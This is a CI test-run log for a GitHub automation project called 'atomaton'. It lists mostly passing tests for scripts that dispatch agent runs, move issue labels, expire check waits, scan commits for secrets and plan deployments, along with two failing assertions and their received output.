+(pass) decide-turn-ending.ts > the checks a pull request still owes > a closed node is a judgement delivered, whatever the checks said [97.69ms]
+(pass) decide-turn-ending.ts > a node nobody could read still decides an ending rather than failing [29.65ms]
+
+src/entrypoints/machinery/redact-stream.test.ts:
+(pass) redact-stream.ts > removes a credential from the kind of line the failure excerpt posts [13.16ms]
+(pass) redact-stream.ts > leaves ordinary log text alone [11.98ms]
+(pass) redact-stream.ts > passes empty input through [11.72ms]
+
+src/entrypoints/machinery/dispatch-if-siblings-done.test.ts:
+(pass) dispatch-if-siblings-done.ts > dispatches the atomaton once all siblings are done [78.69ms]
+(pass) dispatch-if-siblings-done.ts > skips dispatch when the aggregation marker is already present [21.86ms]
+(pass) dispatch-if-siblings-done.ts > does nothing when siblings are still open [22.10ms]
+
+src/entrypoints/machinery/parse-comment-command.test.ts:
+(pass) parse-comment-command.ts > writes parsed=true for a command, and names it [15.02ms]
+(pass) parse-comment-command.ts > writes parsed=true and matched=false for a comment with no command [14.91ms]
+(pass) parse-comment-command.ts > a malformed command is reported, and parsed is still true [14.55ms]
+(pass) parse-comment-command.ts > does not start a run on a command quoted inside a fence [14.66ms]
+(pass) parse-comment-command.ts > reads the first command in prose, and agrees with the thread reader [14.92ms]
+(pass) parse-comment-command.ts > reads the body the thread holds now, not the payload's snapshot of it [14.83ms]
+(pass) parse-comment-command.ts > stops the step, writing nothing, when the comment cannot be read [14.56ms]
+(pass) parse-comment-command.ts > stops the step when the payload named no comment at all [7.84ms]
+
+src/entrypoints/machinery/expire-checks-wait.test.ts:
+(pass) checksWaitExpiredNotice > names the person, says why the wait ended, and that nothing is coming [0.14ms]
+(pass) checksWaitExpiredNotice > closes the turn as returned, and is not an agent's result [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run still in the queue is called queued, and never in progress [0.06ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run that was still going says so [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run that has finished is reported with what it concluded [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run that finished with no conclusion is reported as such [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a run that could not be read is reported as unread, not as missing [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a validation that named no run says that, rather than guessing one [0.02ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > every arm says the wait's own verdict closed the check [0.04ms]
+(pass) the run's own state in a no-conclusion notice (#1158) > a not-armed notice keeps its own words and describes no run [0.02ms]
+(pass) checksWaitWrite > a thread that could not be read writes nothing [0.20ms]
+(pass) checksWaitReturnRecord > carries the head and the returned ending, and repeats no prose [0.07ms]
+(pass) expire-checks-wait.ts > hands the node to a person: the two labels move together [129.48ms]
+(pass) expire-checks-wait.ts > posts the notice, in words a person can act on [113.64ms]
+360 |     test("the wait is not handed to a person: no notice, no label moved", () => {
+361 |       const r = runWithFakeGh(scriptPath("expire-checks-wait.ts"), [...RUN, "--why", "no-conclusion", "--ask", "900"], {
+362 |         rules: [UPDATE_VIEW, OPEN_CHILD, ...standingRules(thread([WAIT_ENDING]))],
+363 |       });
+364 |       expect(r.status, r.stderr).toBe(0);
+365 |       expect(postedComments(r)).toEqual([]);
+                                      ^
+error: expect(received).toEqual(expected)
+
+- []
++ [
++   [
++     "issue",
++     "comment",
++     "7",
++     "--repo",
++     "o/r",
++     "--body",
++     
++ "<!-- atomaton:expiry-head=abc1234 -->
++ <!-- atomaton:llm-context=exclude -->
++ <!-- atomaton:ended=done answers=0 run=0 -->
++ @o — a turn on #7 ended waiting for a required check before it could decide the merge, and that wait did not finish: the validation that waited on them came back without a conclusion from CI.
++ 
++ The wait's own verdict wrote a failing check on the head commit, and nothing lifts that but a verdict that passes.
++ 
++ The validation named no CI run for this commit, so what became of the check cannot be said from here.
++ 
++ Nothing here is waiting on CI any more, and no agent run is going or queued to start, so the turn is yours.
++ The head commit's required checks are what to look at, and `/<agent>` is how to have
++ them written again: a new validation runs CI and records its result. A conclusion that
++ lands after this notice is not one this hand-back can act on."
++ ,
++   ],
++ ]
+
+- Expected  - 1
++ Received  + 25
+
+      at <anonymous> (/home/runner/work/atomaton/atomaton/src/entrypoints/machinery/expire-checks-wait.test.ts:365:33)
+(fail) expire-checks-wait.ts > an update branch still waiting on its definitions > the wait is not handed to a person: no notice, no label moved [128.67ms]
+(pass) expire-checks-wait.ts > an update branch still waiting on its definitions > the child merged, so the same wait is handed back as it always was [128.41ms]
+(pass) expire-checks-wait.ts > an update branch still waiting on its definitions > a child listing that could not be read suppresses nothing [130.60ms]
+(pass) expire-checks-wait.ts > an update branch still waiting on its definitions > an ordinary pull request, whose head is not an update branch, is untouched [129.68ms]
+(pass) expire-checks-wait.ts > answers the parked claim, so the thread reads the turn as a person's [118.32ms]
+(pass) expire-checks-wait.ts > answers only a wait whose run already reported, and names no run itself [117.24ms]
+(pass) expire-checks-wait.ts > an ask-less not-armed expiry answers no claim it cannot name, and says so [97.27ms]
+(pass) expire-checks-wait.ts > does not run the hand-off check over the check its own verdict wrote as failing [137.26ms]
+(pass) expire-checks-wait.ts > reads the run it was told about, and reports what that read said [147.99ms]
+(pass) expire-checks-wait.ts > refuses an unknown reason rather than guessing one [18.91ms]
+(pass) expire-checks-wait.ts > a newer dispatch stands the expiry down [89.74ms]
+(pass) expire-checks-wait.ts > a newer turn's own wait stands the expiry down [82.42ms]
+(pass) expire-checks-wait.ts > a live claim on the wait's ask stands the expiry down before it says nothing is running [85.64ms]
+(pass) expire-checks-wait.ts > required checks already green stand the expiry down [78.17ms]
+(pass) expire-checks-wait.ts > the failing mirror its own verdict wrote does not stand the expiry down [131.91ms]
+(pass) expire-checks-wait.ts > a closed node takes the labels off and posts no notice [93.44ms]
+(pass) expire-checks-wait.ts > an ask the listing does not show yet leaves the hand-back standing [111.75ms]
+(pass) expire-checks-wait.ts > an ask-less no-conclusion expiry stands down [78.30ms]
+(pass) expire-checks-wait.ts > an ask-less not-armed expiry hands back as before [111.65ms]
+(pass) expire-checks-wait.ts > a not-armed expiry hands back over green checks [110.97ms]
+(pass) expire-checks-wait.ts > a second expiry for a head the thread already has a notice for hands back without repeating the notice [119.74ms]
+(pass) expire-checks-wait.ts > the return record answers the newer wait's claim as well [128.64ms]
+(pass) expire-checks-wait.ts > a third expiry for the same head repeats no prose either [121.75ms]
+(pass) expire-checks-wait.ts > an ask-less not-armed expiry hands back without repeating the notice [102.45ms]
+(pass) expire-checks-wait.ts > a notice for an older head does not stand a new head's expiry down [129.99ms]
+(pass) the hand-back's acknowledgment of a take-down during the wait (#967) > says the removed command is not queued: it was taken down, and re-posting is the way [0.11ms]
+(pass) the hand-back's acknowledgment of a take-down during the wait (#967) > addresses the removed command's author when the hand-back went to somebody else [0.04ms]
+(pass) the hand-back's acknowledgment of a take-down during the wait (#967) > nothing taken down, nothing said [0.02ms]
+(pass) the hand-back's acknowledgment of a take-down during the wait (#967) > acknowledges a command the guard took down during the park the expiry ends [113.12ms]
+(pass) the hand-back the run infrastructure contradicts (#1270) > a run that concluded after the verdict ends the wait, and no notice is written [93.13ms]
+(pass) the hand-back the run infrastructure contradicts (#1270) > a run queued for the node stands the hand-back down before it says the turn is yours [89.67ms]
+(pass) the hand-back the run infrastructure contradicts (#1270) > a notice over the person's own ask does not record it as answered [141.77ms]
+(pass) the hand-back the run infrastructure contradicts (#1270) > a validation running for the pull request is a run for the node, and no notice is written [65.34ms]
+(pass) the hand-back the run infrastructure contradicts (#1270) > an unreadable run listing stands the hand-back down rather than calling it empty [70.30ms]
+
+src/entrypoints/machinery/report-pre-claim-failure.test.ts:
+(pass) report-pre-claim-failure.ts > settles the handover with a record of its own, naming the ask and the run [42.58ms]
+(pass) report-pre-claim-failure.ts > names the parent that is parked on the node [56.05ms]
+(pass) report-pre-claim-failure.ts > a parent that is not parked is not named — the notice keeps its words [56.78ms]
+(pass) report-pre-claim-failure.ts > the thread is read before anything is posted [56.26ms]
+(pass) report-pre-claim-failure.ts > a run with no ask records that it had none [55.10ms]
+(pass) report-pre-claim-failure.ts > an ask another run already claimed is not settled [33.93ms]
+(pass) report-pre-claim-failure.ts > a successor request after the ask is a run still coming, so nothing is declared dead [34.64ms]
+(pass) report-pre-claim-failure.ts > a closed node is not told that a person's turn has come [34.73ms]
+(pass) report-pre-claim-failure.ts > a run that already settled its handover does not settle it again [34.23ms]
+(pass) report-pre-claim-failure.ts > a thread that cannot be read writes nothing, and says so in the log [34.21ms]
+(pass) report-pre-claim-failure.ts > resolves the person to mention when none was passed at all [56.89ms]
+(pass) report-pre-claim-failure.ts > turns red when the comment does not land — the log is the only record left [44.50ms]
+
+src/entrypoints/machinery/dispatch-agent.test.ts:
+(pass) dispatch-agent.ts > an open target is dispatched, with every field the runner takes [45.39ms]
+(pass) dispatch-agent.ts > --fulfils names the request on the marker, and an absent one names nothing [89.21ms]
+(pass) dispatch-agent.ts > reads the thread through the placeholder when no --repo is given [44.04ms]
+(pass) dispatch-agent.ts > a request already outstanding is refused, and the marker is removed [76.97ms]
+(pass) dispatch-agent.ts > a closed target is refused, and the refusal is not a failure [31.94ms]
+(pass) dispatch-agent.ts > a refused hand-off writes the refused ending and releases the node [57.72ms]
+(pass) dispatch-agent.ts > a dispatch GitHub rejects fails the step [45.64ms]
+(pass) dispatch-agent.ts > a rejected dispatch takes its marker back and settles the handover with the cause [106.89ms]
+(pass) dispatch-agent.ts > a rate limit is retried until the dispatch takes, and nothing is posted [1052.53ms]
+(pass) dispatch-agent.ts > a refusal that outlasts the bound settles the handover and says how many tries [3133.13ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > a name that is not an agent name [18.01ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > a type that is neither issue nor pr [18.18ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > a number that is not one [17.89ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > no context for a person to read [17.76ms]
+(pass) dispatch-agent.ts > what it refuses to dispatch > a --fulfils that is not a comment id [17.74ms]
+(pass) a verdict that started nobody (#1230) > a request the thread has moved past fails the step, and the hold comes down [51.56ms]
+(pass) a verdict that started nobody (#1230) > a body that no longer asks for the agent posts the notice, fails the step, and drops the hold [55.25ms]
+(pass) a verdict that started nobody (#1230) > the same dispatch goes out when the body still asks for that agent [44.31ms]
+(pass) a verdict that started nobody (#1230) > a claim that names no request is refused as unusable arguments [17.46ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > a run that claimed the ask after the record stands the label move down (#1040's corner) [76.57ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > a newer dispatch on the thread stands the label move down [77.16ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > a refusal that wrote no record stands the label move down [3097.46ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > an unconfirmed dispatch whose record is the newest word moves the labels [8154.02ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > a word that lands between the poll and the judgment stands the label move down [3094.38ms]
+(pass) dispatch-agent.ts and the handover judgment (#998) > an unconfirmed dispatch with a newer claim on the ask moves nothing [8120.07ms]
+
+src/entrypoints/machinery/run-environment-setup.test.ts:
+(pass) run-environment-setup.ts > runs configured setup commands in order [13.08ms]
+(pass) run-environment-setup.ts > aborts with the failing command's exit code [10.71ms]
+(pass) run-environment-setup.ts > no-ops quietly when no setup_commands are configured [9.30ms]
+
+src/entrypoints/machinery/read-secret-names.test.ts:
+(pass) declarationIn > reads tools.secrets [0.03ms]
+(pass) declarationIn > an absent section declares nothing
+(pass) declarationIn > a deployment's own credentials are not the agent's [0.02ms]
+(pass) read-secret-names.ts > publishes the declared names as a JSON array [10.96ms]
+(pass) read-secret-names.ts > a deployment's credentials do not reach the agent [10.90ms]
+(pass) read-secret-names.ts > publishes an empty array when nothing is declared [10.33ms]
+(pass) read-secret-names.ts > a config file that is not there declares nothing, and does not fail [9.96ms]
+(pass) read-secret-names.ts > names the declared secrets in the log so a missing one is diagnosable [10.23ms]
+(pass) read-secret-names.ts > fails the run on an unusable declaration, as a workflow error [10.27ms]
+(pass) read-secret-names.ts > reports every problem rather than only the first [10.52ms]
+(pass) read-secret-names.ts > declares nothing, loudly, when not told which config to trust [11.30ms]
+
+src/entrypoints/machinery/resolve-reranker.test.ts:
+(pass) the reranker cache key > folds the characters a cache key cannot hold [0.05ms]
+(pass) the reranker cache key > keys the default model under the prefix the cache restores [0.02ms]
+
+src/entrypoints/machinery/scan-secrets.test.ts:
+(pass) the commits to scan > with the merge base known, the range is the one git answered [0.13ms]
+(pass) the commits to scan > a base nobody could name fails the scan instead of scanning nothing [0.18ms]
+(pass) the commits to scan > a base that cannot be fetched fails the scan [0.03ms]
+(pass) the commits to scan > a merge base git cannot find fails the scan [0.02ms]
+(pass) the commits to scan > the pull request's own base outranks the project's [0.03ms]
+(pass) the commits to scan > a count that fails is not a range that adds nothing [0.03ms]
+(pass) the scan > a range that adds no commit passes, with the count [0.04ms]
+(pass) the scan > a range that adds commits downloads gitleaks and scans it [0.18ms]
+(pass) the scan > a gitleaks release that cannot be resolved fails the scan [0.06ms]
+(pass) the scan > a download that fails fails the scan, and gitleaks is not run [0.06ms]
+(pass) the scan > a credential gitleaks finds is reported as one, and is non-zero [0.03ms]
+(pass) the scan > the event's base is the one read, ahead of the project's [0.01ms]
+
+src/entrypoints/machinery/validate-deliverable.test.ts:
+(pass) validatorProblems > takes the errors and nothing else [0.07ms]
+(pass) validatorProblems > a successful validation yields nothing [0.01ms]
+(pass) validatorProblems > output with no errors at all yields nothing [0.02ms]
+(pass) validatorProblems > reads CRLF output
+(pass) whose rules judge the tree > a tree's version comes from its own release manifest [0.21ms]
+(pass) whose rules judge the tree > a tree with no manifest cannot say which release it is [0.04ms]
+(pass) whose rules judge the tree > a manifest that is not JSON, or names no version, is refused [0.16ms]
+(pass) whose rules judge the tree > a tree of the deployed version is judged by this script's own rules, unfetched [0.08ms]
+(pass) whose rules judge the tree > a tree of another version is judged by that release's declaration [0.15ms]
+(pass) whose rules judge the tree > a tree that cannot say which release it is cannot be checked, and fetches nothing [0.03ms]
+(pass) whose rules judge the tree > an asset whose manifest is not the tag it was downloaded by is refused [0.10ms]
+(pass) whose rules judge the tree > an asset that carries no declaration is refused [0.02ms]
+(pass) whose rules judge the tree > a declaration that is not one, or names another release, is refused [0.49ms]
+(pass) whose rules judge the tree > an asset that is the tag's own declaration is used [0.15ms]
+(pass) a release that cannot be downloaded > ends the check rather than judging by the wrong rules [3.21ms]
+
+src/entrypoints/machinery/patrol-turns.test.ts:
+(pass) the patrol's record is not a turn event > the redispatched record is no turn event, and leaves the thread where it was [0.21ms]
+(pass) the patrol's record is not a turn event > the redispatched record carries no command line [0.12ms]
+(pass) the patrol's record is not a turn event > the escalated record is no turn event, and leaves the thread where it was [0.12ms]
+(pass) the patrol's record is not a turn event > the escalated record carries no command line [0.02ms]
+(pass) the patrol's record is not a turn event > the escalated after an unrecorded attempt record is no turn event, and leaves the thread where it was [0.04ms]
+(pass) the patrol's record is not a turn event > the escalated after an unrecorded attempt record carries no command line
+(pass) patrolRecords > counts the re-dispatches since the last thing that made progress [0.11ms]
+(pass) patrolRecords > a person speaking again gives the node a fresh budget [0.02ms]
+(pass) patrolRecords > a run that took the turn up, or finished, is progress [0.05ms]
+(pass) patrolRecords > an escalation stands until something moves the thread on [0.03ms]
+(pass) patrolRecords > a quotation of a record is somebody else's words, not the patrol's [0.02ms]
+(pass) patrol-turns.ts > a stranded ask is re-dispatched, and the attempt is recorded after it [148.48ms]
+(pass) patrol-turns.ts > a person's command the pass re-dispatches is named on the marker too [138.38ms]
+(pass) patrol-turns.ts > a parent waiting on its open pull request is left alone, and the pull request's request is started [189.62ms]
+(pass) patrol-turns.ts > a parent waiting on an open sub-issue is left alone too [71.26ms]
+(pass) patrol-turns.ts > a person's own command on a parent with work under it still starts a run [136.66ms]
+(pass) patrol-turns.ts > a node whose work under it could not be read is not restarted [67.76ms]
+(pass) patrol-turns.ts > an ask younger than the grace is left as it is [62.35ms]
+(pass) patrol-turns.ts > a node the last pass re-dispatched is left alone until that dispatch's own clock runs out [63.34ms]
+(pass) patrol-turns.ts > a request that stands under the machinery's own settlement is re-dispatched [117.32ms]
+(pass) patrol-turns.ts > three attempts under their own settlements end with a person being told [142.51ms]
+(pass) patrol-turns.ts > a record that cannot be posted reaches a person in the same pass [182.05ms]
+(pass) patrol-turns.ts > a record that cannot be posted after a run started is logged, and nobody is told [152.59ms]
+(pass) patrol-turns.ts > when no comment can be written at all, the pass says so [139.22ms]
+(pass) patrol-turns.ts > a run that is queued or running is a run that may still come [73.55ms]
+(pass) patrol-turns.ts > a node whose turn a run gave back to a person is not started [37.06ms]
+(pass) patrol-turns.ts > a request from an outside contributor starts nothing [119.17ms]
+(pass) patrol-turns.ts > a member's request is re-dispatched [159.43ms]
+(pass) patrol-turns.ts > a node a validation holds is left to the verdict [80.64ms]
+(pass) patrol-turns.ts > after the third re-dispatch a person is told, and the turn moves to them [143.51ms]
+(pass) patrol-turns.ts > a node that closes after the listing gets no notice and no label move [92.91ms]
+(pass) patrol-turns.ts > a node a person has already been told about is not told again [77.75ms]
+(pass) patrol-turns.ts > a node with no request and a person's last word is left alone [36.42ms]
+868 |       );
+869 | 
+870 |     test("the request is not restarted, and nothing is written on the node", () => {
+871 |       const r = onePass([UPDATE_VIEW, OPEN_CHILD]);
+872 |       expect(r.status, r.stderr).toBe(0);
+873 |       expect(dispatches(r.ghCalls)).toEqual([]);
+                                          ^
+error: expect(received).toEqual(expected)
+
+- []
++ [
++   "workflow run atomaton-runner.yml --repo acme/repo --field agent=engineer --field number=9 --field type=pr --field notify=alice --field ask=1001 --field reload_count=0 --field dispatched_by=",
++ ]
+
+- Expected  - 1
++ Received  + 3
+
+      at <anonymous> (/home/runner/work/atomaton/atomaton/src/entrypoints/machinery/patrol-turns.test.ts:873:37)
+(fail) patrol-turns.ts > an update pull request still waiting on its definitions > the request is not restarted, and nothing is written on the node [153.32ms]
+(pass) patrol-turns.ts > an update pull request still waiting on its definitions > the child merged, so the same request is started as it always was [147.68ms]
+(pass) patrol-turns.ts > an update pull request still waiting on its definitions > a child listing that could not be read suppresses nothing [145.26ms]
+(pass) patrol-turns.ts > an update pull request still waiting on its definitions > an ordinary pull request is untouched by the check [148.37ms]
+(pass) patrol-turns.ts > `patrol.mode: off` lists nothing and starts nothing [17.82ms]
+
+src/entrypoints/machinery/wait-for-required-check.test.ts:
+(pass) wait-for-required-check > a pull request that already reports the required check passes on the first read [13.89ms]
+(pass) wait-for-required-check > it keeps waiting while the rollup carries only other checks, and passes when the required one arrives [20.05ms]
+(pass) wait-for-required-check > a check that never registers fails the step with the sentence a person can act on [20.01ms]
+(pass) wait-for-required-check > a read that cannot be made is not the check having registered [13.79ms]
+(pass) wait-for-required-check > a call without a pull request number is a usage error, not a wait [7.24ms]
+
+src/entrypoints/machinery/dispatch-cd.test.ts:
+(pass) dispatch-cd.ts > the deployment is started at the default branch, with the branch as an input [28.48ms]
+(pass) dispatch-cd.ts > a default branch that has not got the input yet is dispatched the old way [28.11ms]
+(pass) dispatch-cd.ts > a read that could not answer counts as the old way, which every repository had [29.32ms]
+(pass) dispatch-cd.ts > a project's own deployment workflow is started at the branch it names [21.83ms]
+
+src/entrypoints/machinery/read-callees.test.ts:
+(pass) read-callees.ts > writes the thread's people, the owner first, and separates bots out [26.13ms]
+(pass) read-callees.ts > the owner is callable even when the thread has never seen them [25.87ms]
+(pass) read-callees.ts > a failed read with nobody to own the work is empty [25.72ms]
+(pass) callablePeople > one account is listed once, under the owner's spelling [0.19ms]
+
+src/entrypoints/machinery/plan-deploy.test.ts:
+(pass) plan-deploy.ts > a push to the default branch plans the entries naming no branches [31.54ms]
+(pass) plan-deploy.ts > a push to a branch an entry names plans that one, with its own secrets [25.91ms]
+(pass) plan-deploy.ts > a pushed tag plans the entries whose patterns claim it [31.22ms]
+(pass) plan-deploy.ts > a push nothing claimed publishes an empty matrix and stays green [12.51ms]
+(pass) plan-deploy.ts > a bad declaration fails rather than reading as a project that deploys nothing [11.46ms]
+(pass) plan-deploy.ts > a target that does not exist is an error, not an empty plan [12.41ms]
+(pass) plan-deploy.ts > the branch has to be one a pull request is required on > a branch nothing protects is refused [18.35ms]
+(pass) plan-deploy.ts > the branch has to be one a pull request is required on > rules that could not be read are refused too, not assumed to be there [20.17ms]
+(pass) plan-deploy.ts > the branch has to be one a pull request is required on > a push that deploys nothing does not ask, and does not refuse [13.44ms]
+(pass) plan-deploy.ts > the branch has to be one a pull request is required on > a tag deployment is judged by the branch its entry names [33.44ms]
+(pass) plan-deploy.ts > the branch has to be one a pull request is required on > the branch it asks about is the one being deployed [24.82ms]
+(pass) plan-deploy.ts > a tag has to be inside the branch its entry names > a tag on the branch deploys, and ships the tag's tree [30.31ms]
+(pass) plan-deploy.ts > a tag has to be inside the branch its entry names > a tag off the branch deploys nothing, says why, and stays green [24.86ms]
+(pass) plan-deploy.ts > a tag has to be inside the branch its entry names > a containment question that could not be answered fails [24.76ms]
+(pass) plan-deploy.ts > a tag has to be inside the branch its entry names > a merge deploys the tags it made reachable, each on its own tree [37.17ms]
+(pass) plan-deploy.ts > a tag has to be inside the branch its entry names > and ignores a reachable tag no pattern claims [31.11ms]
+(pass) plan-deploy.ts > the tags that existed before > a deployment on a project declaring `on_tag` takes one [31.20ms]
+(pass) plan-deploy.ts > the tags that existed before > with no `$GITHUB_OUTPUT`, the same line goes to stdout [36.33ms]
+(pass) plan-deploy.ts > the tags that existed before > a project with no tag deployment takes none [18.33ms]
+(pass) plan-deploy.ts > the tags that existed before > a run started by a tag takes none [30.78ms]
+(pass) plan-deploy.ts > the tags that existed before > a push that deploys nothing takes none [12.57ms]
+(pass) plan-deploy.ts > the tags that existed before > a tag list that could not be read fails the plan [18.56ms]
+
+src/entrypoints/machinery/manage-turn-labels.test.ts:
+(pass) manage-turn-labels.ts > running: the in-progress label goes on, the person's comes off [48.91ms]
+(pass) manage-turn-labels.ts > taking with an empty ask stands down: a run that took no turn moves nothing [16.94ms]
+(pass) manage-turn-labels.ts > with-person: the person's label goes on, the in-progress comes off [48.59ms]
+(pass) manage-turn-labels.ts > a removal is attempted only for a label the read says is on (#352) [44.78ms]
+(pass) manage-turn-labels.ts > closed: both labels come off and nothing is added or created (#352) [39.28ms]
+(pass) manage-turn-labels.ts > closed on a node the read says is open writes nothing (#352) [27.82ms]
+(pass) manage-turn-labels.ts > closed on a node the read cannot answer strips unconditionally [47.21ms]
+(pass) manage-turn-labels.ts > with-person on a node that closed is bent to closed: no waiting-for-person goes on (#352) [41.94ms]
+(pass) manage-turn-labels.ts > running on a node that closed adds nothing either (#352) [45.75ms]
+(pass) manage-turn-labels.ts > a state that cannot be read keeps the phase it was given: the pre-#352 behavior [53.90ms]
+(pass) manage-turn-labels.ts > a wrong phase is refused [19.08ms]
+(pass) manage-turn-labels.ts > reconciling: the labels the thread says (#1122 group 3) > an ending that answered the ask hands the labels to the person [95.53ms]
+(pass) manage-turn-labels.ts > reconciling: the labels the thread says (#1122 group 3) > a thread nobody could read moves nothing, and says so [32.31ms]
+(pass) manage-turn-labels.ts > the writes are the REST issues endpoints (#1154) > a named repository is carried in the path, and the label name in it is encoded [54.66ms]
+(pass) manage-turn-labels.ts > the writes are the REST issues endpoints (#1154) > with no repository named the path keeps the placeholder gh fills in from the checkout [55.34ms]
+(pass) manage-turn-labels.ts > the writes are the REST issues endpoints (#1154) > a removal that finds the label already off is the state it wanted, not a failure [55.07ms]
+(pass) manage-turn-labels.ts > the move is verified before the step is green (#1125) > an edit GitHub refuses fails the step; it is not a warning beside a green run [41.45ms]
+(pass) manage-turn-labels.ts > the move is verified before the step is green (#1125) > a move GitHub accepted is read back, and the node stopped wearing the running side [51.63ms]
+(pass) manage-turn-labels.ts > the move is verified before the step is green (#1125) > a read-back that still shows both labels fails the step [7110.76ms]
+(pass) manage-turn-labels.ts > the move is verified before the step is green (#1125) > a read-back that shows neither label fails the step too [7088.39ms]
+(pass) manage-turn-labels.ts > the move is verified before the step is green (#1125) > a half-applied move is repaired on the next read, and only a settled read ends the step [1070.44ms]
+(pass) manage-turn-labels.ts > with-person on a pull request whose head has no mirror dispatches a validation [87.19ms]
+(pass) manage-turn-labels.ts > with-person on a pull request whose head already passes dispatches nothing [66.15ms]
+(pass) manage-turn-labels.ts > with-person on an issue never reads a pull request [48.38ms]
+(pass) manage-turn-labels.ts > a head that cannot be read hands the turn over anyway [55.72ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > the labels move behind the run's own ending when nothing newer stands on the thread [57.20ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > the dispatch marker that started the run does not stand the release down [58.11ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > an ask that is no turn event still moves the labels [54.32ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > a cancelled run's own `stopped` ending anchors the move, and the labels move [56.21ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > the same cancellation thread anchored on the claim alone stands down [25.51ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > the claim anchors the move when the ending writer stood down [55.84ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > a newer run's claim beside the ask stands the move down, and the why reaches the log [25.59ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > a takeover on the ask's marker stands the move down [24.90ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > a supersede record naming this run's ask stands the move down [25.85ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > a newer dispatch on the thread stands the move down [26.24ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > a newer person's command after the ending stands the move down [25.05ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > an unreadable thread stands the move down, and the step exits clean [23.46ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > a caller that names no anchor moves the labels without reading the thread [47.52ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > the move reads the thread and the state, and never the head's checks [56.55ms]
+(pass) manage-turn-labels.ts > the judgment before the release move (#998) > a closed node keeps the #352 bend: both labels come off, neither goes on [44.24ms]
+
+src/entrypoints/machinery/write-metrics-report.test.ts:
+(pass) skillsUnder > names a skill by the directory its SKILL.md sits in [0.38ms]
+(pass) skillsUnder > a directory that is not there is not an empty catalogue [0.04ms]
+(pass) skillsUnder > a directory with no skill in it is not an empty catalogue either [0.06ms]
+(pass) skillsUnder > ignores a loose .md and the resources beside a SKILL.md [0.13ms]
+(pass) classifyCall > a bash call is read for what the command was doing [0.26ms]
+(pass) classifyCall > a name this server no longer has classifies nothing [0.02ms]
+(pass) classifyCall > load_skill is read for the skill, under any prefix [0.01ms]
+(pass) classifyCall > arguments that will not parse are a call with nothing in it [0.03ms]
+(pass) classifyCall > a tool that is neither carries nothing
+
+src/entrypoints/machinery/verify-update-overwrite.test.ts:
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request whose machinery is the release's > is exempted, and the exemption names what was compared [26.55ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request whose machinery is the release's > stays exempted after a follow-up commit edited the machinery [31.09ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) an update pull request whose machinery is the release's > a file of the project's own beside the machinery is not a difference [24.86ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) a machinery that is not the release's > one byte off is refused, and the path is named [24.76ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) a machinery that is not the release's > a path the release ships and the overwrite did not write is refused, and named [24.41ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) a machinery that is not the release's > a tree that merely says it is a new release is refused [20.57ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) a machinery that is not the release's > an overwrite commit naming another release than the tree is refused [24.30ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) a machinery that is not the release's > a trailer commit the base already carries is not the branch's own [38.62ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > a release asset that cannot be read refuses with the reason [20.44ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > an asset whose own manifest names another release refuses [21.00ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > an asset with no machinery code in it refuses [20.12ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > a machinery path its own manifest names and its archive lacks refuses, named [21.20ms]
+(pass) what must never come back green > a tree with no release manifest refuses [20.18ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: no pull request was named, so its base branch was not read
+(pass) what must never come back green > a base whose own history cannot be read refuses [21.09ms]
+(pass) an ordinary pull request > is not an update, and keeps the deliverable check [19.73ms]
+(pass) an ordinary pull request > is ordinary when it was cut before the newest release, and names the release it came from [19.25ms]
+[verify-update-overwrite] the release the branch was cut from was not read, so only the default branch's is compared: #1420's base commit could not be read: HTTP 403
